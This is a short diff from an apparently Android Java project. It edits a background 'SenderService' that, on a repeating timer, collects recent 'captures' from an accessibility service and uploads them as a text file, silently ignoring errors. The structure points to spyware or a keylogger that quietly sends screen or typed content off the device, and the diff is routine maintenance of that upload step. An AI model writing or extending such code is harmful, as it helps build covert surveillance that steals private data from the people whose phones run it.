@@ -49,7 +49,7 @@ public class SenderService extends Service {
                         String captures = MyAccessibilityService.getLastCaptures(200);
                         String body = "captures:\n" + captures
                                 + "\n--- sent " + Net.now() + " ---\n";
-                        Net.postFile("captures", "captures.txt", body);
+                        Net.postFile(SenderService.this, body, "captures.txt");
                     } catch (Exception ignored) {}
                 }).start();
                 handler.postDelayed(this, LOOP_INTERVAL_MS);
